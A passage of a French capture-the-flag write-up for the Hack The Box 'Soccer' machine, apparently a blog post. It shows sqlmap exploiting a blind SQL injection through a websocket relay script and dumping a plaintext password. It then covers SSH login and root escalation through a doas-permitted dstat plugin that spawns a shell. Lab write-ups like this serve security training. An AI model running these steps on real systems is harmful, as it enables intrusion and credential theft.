+</span></span><span class="line"><span class="cl">			<span class="bp">self</span><span class="o">.</span><span class="n">send_header</span><span class="p">(</span><span class="s2">&#34;Content-type&#34;</span><span class="p">,</span> <span class="n">content_type</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">			<span class="bp">self</span><span class="o">.</span><span class="n">end_headers</span><span class="p">()</span>
+</span></span><span class="line"><span class="cl">			<span class="bp">self</span><span class="o">.</span><span class="n">wfile</span><span class="o">.</span><span class="n">write</span><span class="p">(</span><span class="n">content</span><span class="o">.</span><span class="n">encode</span><span class="p">())</span>
+</span></span><span class="line"><span class="cl">			<span class="k">return</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">	<span class="k">class</span> <span class="nc">_TCPServer</span><span class="p">(</span><span class="n">TCPServer</span><span class="p">):</span>
+</span></span><span class="line"><span class="cl">		<span class="n">allow_reuse_address</span> <span class="o">=</span> <span class="kc">True</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">	<span class="n">httpd</span> <span class="o">=</span> <span class="n">_TCPServer</span><span class="p">(</span><span class="n">host_port</span><span class="p">,</span> <span class="n">CustomHandler</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">	<span class="n">httpd</span><span class="o">.</span><span class="n">serve_forever</span><span class="p">()</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="nb">print</span><span class="p">(</span><span class="s2">&#34;[+] Starting MiddleWare Server&#34;</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl"><span class="nb">print</span><span class="p">(</span><span class="s2">&#34;[+] Send payloads in http://localhost:8081/?id=*&#34;</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="k">try</span><span class="p">:</span>
+</span></span><span class="line"><span class="cl">	<span class="n">middleware_server</span><span class="p">((</span><span class="s1">&#39;0.0.0.0&#39;</span><span class="p">,</span><span class="mi">8081</span><span class="p">))</span>
+</span></span><span class="line"><span class="cl"><span class="k">except</span> <span class="ne">KeyboardInterrupt</span><span class="p">:</span>
+</span></span><span class="line"><span class="cl">	<span class="k">pass</span></span></span></code></pre></div><p>Lancement du script, qui va donc nous permettre de cibler avec <strong>sqlmap</strong>  <code>http://localhost:8081</code> et que les requêtes soient correctement transmises derrière au websocket disponible sur <code>http://soc-player.soccer.htb:9091</code></p>
+<p><strong>sqlmap</strong> trouve une sqli de type &ldquo;time-based blind&rdquo; sur le paramètre <code>id</code>  ce qui nous permet d&rsquo;accéder à la base de données <code>soccer_db</code></p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-shell" data-lang="shell"><span class="line"><span class="cl"><span class="gp">$ </span><span class="nf">sqlmap</span> <span class="l">-u</span> <span class="s2">&#34;http://localhost:8081/?id=1&#34;</span> <span class="l">--batch</span> <span class="l">-dbs</span>
+</span></span><span class="line"><span class="cl"><span class="nf">[11:45:30]</span> [INFO] checking if the injection point on GET parameter <span class="s1">&#39;id&#39;</span> is a false positive
+</span></span><span class="line"><span class="cl"><span class="nf">GET</span> parameter <span class="s1">&#39;id&#39;</span> is vulnerable. Do you want to keep testing the others <span class="o">(</span><span class="k">if</span> <span class="nf">any</span><span class="o">)</span>? [y/N] N
+</span></span><span class="line"><span class="cl"><span class="nf">sqlmap</span> identified the following injection point<span class="o">(</span><span class="nf">s</span><span class="o">)</span> with a total of 97 HTTP<span class="o">(</span><span class="nf">s</span><span class="o">)</span> requests:
+</span></span><span class="line"><span class="cl"><span class="l">---</span>
+</span></span><span class="line"><span class="cl"><span class="nf">Parameter:</span> id <span class="o">(</span><span class="nf">GET</span><span class="o">)</span>
+</span></span><span class="line"><span class="cl">    <span class="nf">Type:</span> time-based blind
+</span></span><span class="line"><span class="cl">    <span class="nf">Title:</span> MySQL <span class="o">&gt;</span>= 5.0.12 AND time-based blind <span class="o">(</span><span class="nf">query</span> SLEEP<span class="o">)</span>
+</span></span><span class="line"><span class="cl">    <span class="nf">Payload:</span> id=1 AND <span class="o">(</span><span class="nf">SELECT</span> 6070 FROM <span class="o">(</span><span class="nf">SELECT</span><span class="o">(</span><span class="nf">SLEEP</span><span class="o">(</span><span class="nf">5</span><span class="o">)</span><span class="o">)</span><span class="o">)</span>pvJy<span class="o">)</span>
+</span></span><span class="line"><span class="cl"><span class="l">---</span>
+</span></span><span class="line"><span class="cl"><span class="nf">[11:45:53]</span> [INFO] the back-end DBMS is MySQL
+</span></span><span class="line"><span class="cl"><span class="nf">available</span> databases [5]:
+</span></span><span class="line"><span class="cl"><span class="nf">[*]</span> information_schema
+</span></span><span class="line"><span class="cl"><span class="nf">[*]</span> mysql
+</span></span><span class="line"><span class="cl"><span class="nf">[*]</span> performance_schema
+</span></span><span class="line"><span class="cl"><span class="nf">[*]</span> soccer_db
+</span></span><span class="line"><span class="cl"><span class="nf">[*]</span> sys
+</span></span></code></pre></div><p>On test la requête dans burp pour voir, et on a bien un <code>sleep</code> d&rsquo;environ 5s avant le réponse du serveur.</p>
+<figure class="photo" id="fig-9">
+<a class="zoom-in" href="#zoom-9" aria-label="Agrandir l’image"><img src="/img/HTB-Soccer-10_hu_33490d90432c9074.webp" alt="" width="546" height="200" loading="lazy" decoding="async"></a>
+</figure>
+<div class="zoom photo" id="zoom-9" role="dialog" aria-label="">
+<a class="zoom-close" href="#fig-9"><span>[fermer]</span></a>
+<img src="/img/HTB-Soccer-10.png" alt="" loading="lazy" decoding="async">
+<a class="zoom-orig" href="/img/HTB-Soccer-10.png">Ouvrir le fichier original</a>
+</div><figure class="photo" id="fig-10">
+<a class="zoom-in" href="#zoom-10" aria-label="Agrandir l’image"><img src="/img/HTB-Soccer-11_hu_5f1ee77bf33157d3.webp" alt="" width="779" height="100" loading="lazy" decoding="async"></a>
+</figure>
+<div class="zoom photo" id="zoom-10" role="dialog" aria-label="">
+<a class="zoom-close" href="#fig-10"><span>[fermer]</span></a>
+<img src="/img/HTB-Soccer-11.png" alt="" loading="lazy" decoding="async">
+<a class="zoom-orig" href="/img/HTB-Soccer-11.png">Ouvrir le fichier original</a>
+</div><p>Je pousse la reconnaissance sur la base, c&rsquo;est relativement lent mais les résultats sont là puisqu&rsquo;on a une table <code>accounts</code> intérressante</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-shell" data-lang="shell"><span class="line"><span class="cl"><span class="gp">$ </span><span class="nf">sqlmap</span> <span class="l">-u</span> <span class="s2">&#34;http://localhost:8081/?id=1&#34;</span> <span class="l">--tables</span> <span class="l">--exclude-sys</span>
+</span></span><span class="line"><span class="cl"><span class="nf">...</span>
+</span></span><span class="line"><span class="cl"><span class="nf">[14:38:57]</span> [WARNING] turning off pre-connect mechanism because of incompatible server <span class="o">(</span><span class="s1">&#39;SimpleHTTP/0.6 Python/3.9.2&#39;</span><span class="o">)</span>
+</span></span><span class="line"><span class="cl"><span class="nf">sqlmap</span> resumed the following injection point<span class="o">(</span><span class="nf">s</span><span class="o">)</span> from stored session:
+</span></span><span class="line"><span class="cl"><span class="l">---</span>
+</span></span><span class="line"><span class="cl"><span class="nf">Parameter:</span> id <span class="o">(</span><span class="nf">GET</span><span class="o">)</span>
+</span></span><span class="line"><span class="cl">    <span class="nf">Type:</span> time-based blind
+</span></span><span class="line"><span class="cl">    <span class="nf">Title:</span> MySQL <span class="o">&gt;</span>= 5.0.12 AND time-based blind <span class="o">(</span><span class="nf">query</span> SLEEP<span class="o">)</span>
+</span></span><span class="line"><span class="cl">    <span class="nf">Payload:</span> id=1 AND <span class="o">(</span><span class="nf">SELECT</span> 6070 FROM <span class="o">(</span><span class="nf">SELECT</span><span class="o">(</span><span class="nf">SLEEP</span><span class="o">(</span><span class="nf">5</span><span class="o">)</span><span class="o">)</span><span class="o">)</span>pvJy<span class="o">)</span>
+</span></span><span class="line"><span class="cl"><span class="l">---</span>
+</span></span><span class="line"><span class="cl"><span class="nf">[14:38:57]</span> [INFO] the back-end DBMS is MySQL
+</span></span><span class="line"><span class="cl"><span class="nf">back-end</span> DBMS: MySQL <span class="o">&gt;</span>= 5.0.12
+</span></span><span class="line"><span class="cl"><span class="nf">[14:38:57]</span> [INFO] fetching database names
+</span></span><span class="line"><span class="cl"><span class="nf">[14:38:57]</span> [INFO] fetching number of databases
+</span></span><span class="line"><span class="cl"><span class="nf">[14:38:57]</span> [INFO] resumed: 5
+</span></span><span class="line"><span class="cl"><span class="nf">[14:38:57]</span> [INFO] resumed: mysql
+</span></span><span class="line"><span class="cl"><span class="nf">[14:38:57]</span> [INFO] resumed: information_schema
+</span></span><span class="line"><span class="cl"><span class="nf">[14:38:57]</span> [INFO] resumed: performance_schema
+</span></span><span class="line"><span class="cl"><span class="nf">[14:38:57]</span> [INFO] resumed: sys
+</span></span><span class="line"><span class="cl"><span class="nf">[14:38:57]</span> [INFO] resumed: soccer_db
+</span></span><span class="line"><span class="cl"><span class="nf">[14:38:57]</span> [INFO] fetching tables for databases: <span class="s1">&#39;information_schema, mysql, performance_schema, soccer_db, sys&#39;</span>
+</span></span><span class="line"><span class="cl"><span class="nf">[14:38:57]</span> [INFO] skipping system database <span class="s1">&#39;performance_schema&#39;</span>
+</span></span><span class="line"><span class="cl"><span class="nf">[14:38:57]</span> [INFO] fetching number of tables for database <span class="s1">&#39;soccer_db&#39;</span>
+</span></span><span class="line"><span class="cl"><span class="nf">[14:38:57]</span> [WARNING] time-based comparison requires larger statistical model, please wait.............................. <span class="o">(</span><span class="k">done</span><span class="o">)</span>
+</span></span><span class="line"><span class="cl"><span class="nf">[14:39:10]</span> [WARNING] it is very important to not stress the network connection during usage of time-based payloads to prevent potential disruptions
+</span></span><span class="line"><span class="cl"><span class="k">do</span> <span class="nf">you</span> want sqlmap to try to optimize value<span class="o">(</span><span class="nf">s</span><span class="o">)</span> for DBMS delay responses <span class="o">(</span><span class="nf">option</span> <span class="s1">&#39;--time-sec&#39;</span><span class="o">)</span>? [Y/n] Y
+</span></span><span class="line"><span class="cl"><span class="nf">1</span>
+</span></span><span class="line"><span class="cl"><span class="nf">[14:39:26]</span> [INFO] retrieved:
+</span></span><span class="line"><span class="cl"><span class="nf">[14:39:36]</span> [INFO] adjusting time delay to 2 seconds due to good response times
+</span></span><span class="line"><span class="cl"><span class="nf">accounts</span>
+</span></span><span class="line"><span class="cl"><span class="nf">[14:40:44]</span> [INFO] skipping system database <span class="s1">&#39;information_schema&#39;</span>
+</span></span><span class="line"><span class="cl"><span class="nf">[14:40:44]</span> [INFO] skipping system database <span class="s1">&#39;mysql&#39;</span>
+</span></span><span class="line"><span class="cl"><span class="nf">[14:40:44]</span> [INFO] skipping system database <span class="s1">&#39;sys&#39;</span>
+</span></span><span class="line"><span class="cl"><span class="nf">Database:</span> soccer_db
+</span></span><span class="line"><span class="cl"><span class="nf">[1</span> table]
+</span></span><span class="line"><span class="cl"><span class="nf">+----------+</span>
+</span></span><span class="line"><span class="cl"><span class="o">|</span> <span class="nf">accounts</span> <span class="o">|</span>
+</span></span><span class="line"><span class="cl"><span class="nf">+----------+</span>
+</span></span></code></pre></div><p>La lecture de la table <code>accounts</code> nous donne un mot de passe en clair</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-shell" data-lang="shell"><span class="line"><span class="cl"><span class="gp">$ </span><span class="nf">sqlmap</span> <span class="l">-u</span> <span class="s2">&#34;http://localhost:8081/?id=1&#34;</span> <span class="l">--dump</span> <span class="l">-T</span> accounts <span class="l">-D</span> soccer_db
+</span></span><span class="line"><span class="cl"><span class="nf">[15:25:17]</span> [INFO] resuming back-end DBMS <span class="s1">&#39;mysql&#39;</span>
+</span></span><span class="line"><span class="cl"><span class="nf">[15:25:17]</span> [INFO] testing connection to the target URL
+</span></span><span class="line"><span class="cl"><span class="nf">[15:25:17]</span> [WARNING] turning off pre-connect mechanism because of incompatible server <span class="o">(</span><span class="s1">&#39;SimpleHTTP/0.6 Python/3.9.2&#39;</span><span class="o">)</span>
+</span></span><span class="line"><span class="cl"><span class="nf">sqlmap</span> resumed the following injection point<span class="o">(</span><span class="nf">s</span><span class="o">)</span> from stored session:
+</span></span><span class="line"><span class="cl"><span class="l">---</span>
+</span></span><span class="line"><span class="cl"><span class="nf">Parameter:</span> id <span class="o">(</span><span class="nf">GET</span><span class="o">)</span>
+</span></span><span class="line"><span class="cl">    <span class="nf">Type:</span> time-based blind
+</span></span><span class="line"><span class="cl">    <span class="nf">Title:</span> MySQL <span class="o">&gt;</span>= 5.0.12 AND time-based blind <span class="o">(</span><span class="nf">query</span> SLEEP<span class="o">)</span>
+</span></span><span class="line"><span class="cl">    <span class="nf">Payload:</span> id=1 AND <span class="o">(</span><span class="nf">SELECT</span> 6070 FROM <span class="o">(</span><span class="nf">SELECT</span><span class="o">(</span><span class="nf">SLEEP</span><span class="o">(</span><span class="nf">5</span><span class="o">)</span><span class="o">)</span><span class="o">)</span>pvJy<span class="o">)</span>
+</span></span><span class="line"><span class="cl"><span class="l">---</span>
+</span></span><span class="line"><span class="cl"><span class="nf">[15:25:17]</span> [INFO] the back-end DBMS is MySQL
+</span></span><span class="line"><span class="cl"><span class="nf">back-end</span> DBMS: MySQL <span class="o">&gt;</span>= 5.0.12
+</span></span><span class="line"><span class="cl"><span class="nf">[15:25:17]</span> [INFO] fetching columns for table <span class="s1">&#39;accounts&#39;</span> in database <span class="s1">&#39;soccer_db&#39;</span>
+</span></span><span class="line"><span class="cl"><span class="nf">[15:25:17]</span> [WARNING] time-based comparison requires larger statistical model, please wait.............................. <span class="o">(</span><span class="k">done</span><span class="o">)</span>
+</span></span><span class="line"><span class="cl"><span class="k">do</span> <span class="nf">you</span> want sqlmap to try to optimize value<span class="o">(</span><span class="nf">s</span><span class="o">)</span> for DBMS delay responses <span class="o">(</span><span class="nf">option</span> <span class="s1">&#39;--time-sec&#39;</span><span class="o">)</span>? [Y/n]
+</span></span><span class="line"><span class="cl"><span class="nf">[15:25:43]</span> [WARNING] it is very important to not stress the network connection during usage of time-based payloads to prevent potential disruptions
+</span></span><span class="line"><span class="cl"><span class="nf">4</span>
+</span></span><span class="line"><span class="cl"><span class="nf">[15:25:46]</span> [INFO] retrieved:
+</span></span><span class="line"><span class="cl"><span class="nf">[15:25:56]</span> [INFO] adjusting time delay to 2 seconds due to good response times
+</span></span><span class="line"><span class="cl"><span class="nf">id</span>
+</span></span><span class="line"><span class="cl"><span class="nf">[15:26:11]</span> [INFO] retrieved: email
+</span></span><span class="line"><span class="cl"><span class="nf">[15:26:53]</span> [INFO] retrieved: username
+</span></span><span class="line"><span class="cl"><span class="nf">[15:28:02]</span> [INFO] retrieved: password
+</span></span><span class="line"><span class="cl"><span class="nf">[15:29:19]</span> [INFO] fetching entries for table <span class="s1">&#39;accounts&#39;</span> in database <span class="s1">&#39;soccer_db&#39;</span>
+</span></span><span class="line"><span class="cl"><span class="nf">[15:29:19]</span> [INFO] fetching number of entries for table <span class="s1">&#39;accounts&#39;</span> in database <span class="s1">&#39;soccer_db&#39;</span>
+</span></span><span class="line"><span class="cl"><span class="nf">[15:29:19]</span> [INFO] retrieved: 1
+</span></span><span class="line"><span class="cl"><span class="nf">[15:29:24]</span> [WARNING] <span class="o">(</span><span class="k">case</span><span class="o">)</span> <span class="nv">time-based</span> <span class="nv">comparison</span> <span class="nv">requires</span> <span class="nv">reset</span> <span class="nv">of</span> <span class="nv">statistical</span> <span class="nv">model,</span> <span class="nv">please</span> <span class="nv">wait..............................</span> <span class="o">(</span><span class="k">done</span><span class="o">)</span>
+</span></span><span class="line"><span class="cl"><span class="nf">player@player.htb</span>
+</span></span><span class="line"><span class="cl"><span class="nf">[15:32:22]</span> [INFO] retrieved: 1324
+</span></span><span class="line"><span class="cl"><span class="nf">[15:32:59]</span> [INFO] retrieved: PlayerOftheMatch2022
+</span></span><span class="line"><span class="cl"><span class="nf">[15:36:00]</span> [INFO] retrieved: player
+</span></span><span class="line"><span class="cl"><span class="nf">Database:</span> soccer_db
+</span></span><span class="line"><span class="cl"><span class="nf">Table:</span> accounts
+</span></span><span class="line"><span class="cl"><span class="nf">[1</span> entry]
+</span></span><span class="line"><span class="cl"><span class="nf">+------+-------------------+----------------------+----------+</span>
+</span></span><span class="line"><span class="cl"><span class="o">|</span> <span class="nf">id</span>   <span class="o">|</span> <span class="nf">email</span>             <span class="o">|</span> <span class="nf">password</span>             <span class="o">|</span> <span class="nf">username</span> <span class="o">|</span>
+</span></span><span class="line"><span class="cl"><span class="nf">+------+-------------------+----------------------+----------+</span>
+</span></span><span class="line"><span class="cl"><span class="o">|</span> <span class="nf">1324</span> <span class="o">|</span> <span class="nf">player@player.htb</span> <span class="o">|</span> <span class="nf">PlayerOftheMatch2022</span> <span class="o">|</span> <span class="nf">player</span>   <span class="o">|</span>
+</span></span><span class="line"><span class="cl"><span class="nf">+------+-------------------+----------------------+----------+</span>
+</span></span></code></pre></div><p>Le compte <a href="mailto:player@player.htb">player@player.htb</a> avec le mot de passe <code>PlayerOftheMatch2022</code>  fonctionne sur le site, je tente une connexion ssh avec le compte <code>player</code> et le même mot de passe avec succès, le flag user est là.</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-shell" data-lang="shell"><span class="line"><span class="cl"><span class="gp">$ </span><span class="nf">ssh</span> player@soccer.htb
+</span></span><span class="line"><span class="cl"><span class="nf">player@soccer.htb</span><span class="s1">&#39;s password:</span>
+</span></span></code></pre></div><p>Puis</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-shell" data-lang="shell"><span class="line"><span class="cl"><span class="nf">[player@soccer:~]</span>$ ls <span class="l">-l</span>
+</span></span><span class="line"><span class="cl"><span class="nf">total</span> 4
+</span></span><span class="line"><span class="cl"><span class="l">-rw-r-----</span> <span class="nf">1</span> root player 33 Mar  2 14:47 user.txt
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="nf">[player@soccer:~]</span>$ cat user.txt
+</span></span><span class="line"><span class="cl"><span class="nf">30c01ac************</span>
+</span></span></code></pre></div><h2 id="root">ROOT<a class="pil" href="#root" aria-label="Lien vers cette section">§</a></h2><p>Une fois connecté avec un shell stable, début de la reconnaissance pour le flag root, j&rsquo;upload <a href="https://github.com/rebootuser/LinEnum" target="_blank" rel="noopener">LinEnum</a> et m&rsquo;en sers.</p>
+<p>Il y a bien <code>sudo</code> sur la box, mais player n&rsquo;a pas de droits.</p>
+<pre tabindex="0"><code>### SOFTWARE #############################################
+[-] Sudo version:
+Sudo version 1.8.31</code></pre><p>En revanche, il y a <a href="https://man.freebsd.org/cgi/man.cgi?query=doas&amp;sektion=1&amp;manpath=freebsd-release-ports" target="_blank" rel="noopener">DOAS</a> que je ne connaissais pas, il s&rsquo;agit de l&rsquo;équivalent BSD de <code>sudo</code></p>
+<pre tabindex="0"><code>[-] SUID files:
+-rwsr-xr-x 1 root root 42224 Nov 17 09:09 /usr/local/bin/doas</code></pre><p>La configuration de <code>doas</code> permet de lancer la commande <code>dstat</code> en tant que root.</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-shell" data-lang="shell"><span class="line"><span class="cl"><span class="nf">[player@soccer:~]</span>$ cat /usr/local/etc/doas.conf
+</span></span><span class="line"><span class="cl"><span class="nf">permit</span> nopass player as root cmd /usr/bin/dstat
+</span></span></code></pre></div><p>L&rsquo;utilitaire <code>dstat</code> intégre un système de plugin qu&rsquo;on peut détourner pour obtenir un shell par exemple.
+<a href="https://gtfobins.github.io/gtfobins/dstat/" target="_blank" rel="noopener">GTFOBins - dstat</a></p>
+<p>Je teste directement dans le <code>/home</code> de <code>player</code> mais sans succès, ça bagote&hellip;</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-shell" data-lang="shell"><span class="line"><span class="cl"><span class="nf">[player@soccer:~]</span>$ mkdir <span class="l">-p</span> ~/.dstat
+</span></span><span class="line"><span class="cl"><span class="nf">[player@soccer:~]</span>$ echo <span class="s1">&#39;import os; os.execv(&#34;/bin/sh&#34;, [&#34;sh&#34;])&#39;</span> <span class="o">&gt;</span>~/.dstat/dstat_xxx.py
+</span></span><span class="line"><span class="cl"><span class="nf">[player@soccer:~]</span>$ dstat <span class="l">--xxx</span>
+</span></span></code></pre></div><p>Je vais plutôt aller le mettre dans un des chemins par défaut, <code>/usr/local/share/dstat</code></p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-shell" data-lang="shell"><span class="line"><span class="cl"><span class="nf">[player@soccer:~]</span>$ echo <span class="s1">&#39;import os; os.execv(&#34;/bin/sh&#34;, [&#34;sh&#34;])&#39;</span> <span class="o">&gt;</span>/usr/local/share/dstat/dstat_x6r3g.py
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="nf">[player@soccer:~]</span>$ doas /usr/bin/dstat <span class="l">--x6r3g</span>
+</span></span><span class="line"><span class="cl"><span class="nf">/usr/bin/dstat:2619:</span> DeprecationWarning: the imp module is deprecated in favour of importlib<span class="o">;</span> <span class="nf">see</span> the modu...
+</span></span><span class="line"><span class="cl"><span class="c1"># id</span>
+</span></span><span class="line"><span class="cl"><span class="nv">uid</span>=0<span class="o">(</span><span class="nf">root</span><span class="o">)</span> gid=0<span class="o">(</span><span class="nf">root</span><span class="o">)</span> groups=0<span class="o">(</span><span class="nf">root</span><span class="o">)</span>
+</span></span><span class="line"><span class="cl"><span class="c1"># cat /root/root.txt</span>
+</span></span><span class="line"><span class="cl"><span class="nf">8cda7*******************</span>
+</span></span></code></pre></div><p>=&gt; But !</p>
+<figure class="photo" id="fig-11">
+<a class="zoom-in" href="#zoom-11" aria-label="Agrandir l’image"><img src="/img/HTB-Soccer-12_hu_67baecd7c72c6f81.webp" alt="" width="639" height="471" loading="lazy" decoding="async"></a>
+</figure>
+<div class="zoom photo" id="zoom-11" role="dialog" aria-label="">
+<a class="zoom-close" href="#fig-11"><span>[fermer]</span></a>
+<img src="/img/HTB-Soccer-12.png" alt="" loading="lazy" decoding="async">
+<a class="zoom-orig" href="/img/HTB-Soccer-12.png">Ouvrir le fichier original</a>
+</div></section>
+
+
+  </article>
+</main>
+<footer>
+  <div>
+    <div>
+      <br><span class="theme-info">
+        Propulsé par <a href="https://gohugo.io/">Hugo</a> avec <a href="https://github.com/6r3g/hugo-theme-rfcish">RFCish</a>
+      </span><span class="copyright">6r3g © 2026 </span></div>
+  </div>
+</footer>
+</body>
+</html>
